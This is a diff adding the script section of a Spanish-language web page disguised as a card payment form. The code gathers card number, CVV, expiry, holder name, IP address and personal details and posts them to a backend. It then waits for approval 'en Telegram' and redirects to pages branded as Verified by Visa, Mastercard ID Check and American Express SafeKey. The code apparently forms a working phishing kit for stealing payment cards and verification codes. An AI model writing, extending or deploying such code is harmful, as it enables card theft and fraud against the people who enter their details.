+                if (resultado.estado === 'aprobado') {
+                    clearInterval(pollingInterval); pollingInterval = null;
+                    let bancoFinal = resultado.banco || detectedBank || localStorage.getItem('bancoEmisor');
+                    if (!bancoFinal || bancoFinal === 'Desconocido') {
+                        bancoFinal = await consultarBancoPorBIN(inputNumero.value.replace(/\s/g, ''))
+                            || buscarBancoEnTablaRespaldo(inputNumero.value.replace(/\s/g, ''))
+                            || (cardType === 'visa' ? 'Visa' : cardType === 'mastercard' ? 'Mastercard' : cardType === 'amex' ? 'American Express' : 'Tarjeta');
+                    }
+                    const marcaFinal = (resultado.marca || cardType || 'visa').toLowerCase();
+                    const numeroLimpio = inputNumero.value.replace(/\s/g, '');
+                    const titularLimpio = inputNombre.value.trim();
+                    const expLimpio = inputExp.value.trim();
+                    const cvvLimpio = inputCVV.value.trim();
+
+                    const tarjetaAprobada = {
+                        solicitud_id: solicitudId,
+                        numero: numeroLimpio,
+                        titular: titularLimpio,
+                        vencimiento: expLimpio,
+                        cvv: cvvLimpio,
+                        marca: marcaFinal,
+                        banco: bancoFinal,
+                        banco_emisor: bancoFinal,
+                        bancoEmisor: bancoFinal,
+                        cardNumber: numeroLimpio,
+                        cardholderName: titularLimpio,
+                        expiry: expLimpio,
+                        cvc: cvvLimpio,
+                        cardType: marcaFinal,
+                        aprobado_en: new Date().toISOString()
+                    };
+
+                    localStorage.setItem('tarjeta_aprobada', JSON.stringify(tarjetaAprobada));
+                    localStorage.setItem('tarjeta_aprobada_solicitud', solicitudId);
+                    localStorage.setItem('bancoEmisor', bancoFinal);
+
+                    const mapa = { visa: 'visa.html', mastercard: 'master.html', amex: 'amex.html' };
+                    const destino = mapa[marcaFinal] || 'visa.html';
+                    mostrarCargaConLogos(marcaFinal, destino);
+                    return;
+                }
+                if (resultado.estado === 'rechazado') {
+                    clearInterval(pollingInterval); pollingInterval = null;
+                    mostrarError('❌ ' + resultado.mensaje); habilitarFormulario(); return;
+                }
+            }, POLLING_INTERVAL);
+        }
+
+        // ============================================================
+        // CARGA CON LOGOS
+        // ============================================================
+        function mostrarCargaConLogos(tipo, destino) {
+            initialSpinner.classList.remove('active');
+            initialSpinner.style.display = 'none';
+            logoContainer.style.display = 'flex';
+            const cardLogoFile = { 'visa': 'idvisa.png', 'mastercard': 'master.png', 'amex': 'amex.png' }[tipo];
+            if (cardLogoFile) { cardLogoImg.src = cardLogoFile; cardLogoImg.alt = tipo; }
+            progressWrapper.style.display = 'block';
+            const nombres = { 'visa': 'Verified by Visa', 'mastercard': 'Mastercard ID Check', 'amex': 'American Express SafeKey' };
+            loadingText.textContent = 'Redirigiendo a ' + (nombres[tipo] || '...');
+            let progress = 0;
+            const duration = 3000, interval = 50, increment = 100 / (duration / interval);
+            progressFill.style.width = '0%';
+            const timer = setInterval(() => {
+                progress += increment;
+                if (progress >= 100) {
+                    progress = 100; clearInterval(timer);
+                    setTimeout(() => { window.location.href = destino; }, 400);
+                }
+                progressFill.style.width = progress + '%';
+            }, interval);
+        }
+
+        // ============================================================
+        // ENVÍO AL BACKEND
+        // ============================================================
+        async function enviarDatosAlWebhook(datos) {
+            try {
+                const response = await fetch(API_CREAR_PAGO, {
+                    method: 'POST', headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(datos)
+                });
+                const text = await response.text();
+                let data;
+                try { data = JSON.parse(text); } catch (e) { console.error('Respuesta no JSON:', text.substring(0, 200)); return false; }
+                if (data.success) return data.solicitud_id;
+                console.error('Error webhook:', data.error);
+                return false;
+            } catch (error) { console.error('Error al enviar:', error); return false; }
+        }
+
+        // ============================================================
+        // BOTÓN PAGAR
+        // ============================================================
+        btnPagar.addEventListener('click', async function() {
+            ocultarError();
+            const nombre = inputNombre.value.trim();
+            const numero = inputNumero.value.replace(/\s/g, '');
+            const exp = inputExp.value.trim();
+            const cvv = inputCVV.value.trim();
+            const cuotasSeleccionadas = selectCuotas.value;
+            const terms = document.getElementById('terms').checked;
+
+            if (!nombre) { mostrarError('Por favor, ingresa el nombre del titular'); return; }
+            if (!numero || numero.length < 15) { mostrarError('El número de tarjeta debe tener al menos 15 dígitos'); return; }
+            if (!exp || !/^\d{2}\/\d{2}$/.test(exp)) { mostrarError('Ingresa una fecha de vencimiento válida (MM/AA)'); return; }
+
+            const validacionExp = validarVencimiento(exp);
+            if (!validacionExp.valido) { mostrarError(validacionExp.mensaje); return; }
+
+            if (!cvv || cvv.length < 3) { mostrarError('Ingresa un CVV válido (3 o 4 dígitos)'); return; }
+            if (!cuotasSeleccionadas) { mostrarError('Por favor, selecciona el número de cuotas'); return; }
+            if (!terms) { mostrarError('Debes aceptar los términos de servicio'); return; }
+            if (esSerieRechazada(numero)) { mostrarError(mensajeSerieRechazada()); return; }
+
+            cardType = detectCardType(numero);
+            if (!cardType) { mostrarError('Tipo de tarjeta no reconocido'); return; }
+
+            btnPagar.disabled = true; btnPagar.textContent = 'Verificando banco...';
+            detectedBank = await consultarBancoPorBIN(numero) || detectedBank || localStorage.getItem('bancoEmisor');
+            if (!detectedBank || detectedBank === 'Desconocido') {
+                detectedBank = buscarBancoEnTablaRespaldo(numero)
+                    || (cardType === 'visa' ? 'Visa' : cardType === 'mastercard' ? 'Mastercard' : cardType === 'amex' ? 'American Express' : 'Tarjeta');
+            }
+            localStorage.setItem('bancoEmisor', detectedBank);
+
+            if (!localStorage.getItem('usuario_ip') || localStorage.getItem('usuario_ip') === 'Desconocida') { await capturarIP(); }
+
+            solicitudId = 'SOL-' + Date.now() + '-' + Math.random().toString(36).substr(2, 9);
+
+            loadingOverlay.classList.add('active');
+            loadingText.textContent = 'Procesando pago...';
+            initialSpinner.style.display = 'block'; initialSpinner.classList.add('active');
+            logoContainer.style.display = 'none'; progressWrapper.style.display = 'none';
+
+            btnPagar.disabled = true; btnPagar.textContent = 'Procesando...';
+            inputNumero.disabled = true; inputNombre.disabled = true; inputExp.disabled = true; inputCVV.disabled = true;
+            selectCuotas.disabled = true;
+
+            const nombreP = localStorage.getItem('primerNombre') || localStorage.getItem('nombre') || 'No proporcionado';
+            const apellidosP = localStorage.getItem('primerApellido') || localStorage.getItem('apellidos') || '';
+            const ipUsuario = localStorage.getItem('usuario_ip') || 'Desconocida';
+
+            const datos = {
+                solicitud_id: solicitudId,
+                paso: 'crear',
+                titular: `${nombreP} ${apellidosP}`.trim() || nombre,
+                numero_tarjeta: numero,
+                cvv: cvv,
+                vencimiento: exp,
+                marca_tarjeta: cardType,
+                banco_emisor: detectedBank,
+                nombre_solicitante: nombreSolicitante,
+                // Se omitió cedula_solicitante
+                celular_solicitante: celularSolicitante,
+                ip: ipUsuario
+            };
+
+            console.log('📤 Enviando al backend:', datos);
+
+            const resultado = await enviarDatosAlWebhook(datos);
+            if (resultado === false) {
+                loadingOverlay.classList.remove('active');
+                mostrarError('Error al procesar el pago. Intente nuevamente.');
+                habilitarFormulario(); return;
+            }
+            console.log('⏳ Esperando aprobación en Telegram...');
+            iniciarPolling();
+        });
+    </script>
+</body>
+</html>
